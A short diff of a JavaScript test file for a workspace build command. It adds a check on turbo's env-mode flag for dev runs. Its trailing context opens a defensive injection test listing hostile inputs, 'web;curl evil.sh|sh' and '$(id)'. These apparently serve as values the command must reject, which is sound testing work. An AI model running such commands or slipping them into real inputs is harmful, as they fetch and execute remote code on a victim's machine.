@@ -85,6 +85,15 @@ describe('Workspace Build Command', () => {
 			]);
 		});
 
+		it('lets every app of a dev run read what gkm dev tells it', () => {
+			// Strict mode drops what turbo.json does not list, so `--fake` and the
+			// stage of an e2e run stopped at turbo.
+			expect(getTurboArgs('npm', [], { task: 'dev' })[1]).toContain(
+				'--env-mode=loose',
+			);
+			expect(getTurboArgs('npm')[1]).not.toContain('--env-mode=loose');
+		});
+
 		it.each([
 			['a shell separator', 'web;curl evil.sh|sh'],
 			['a command substitution', '$(id)'],
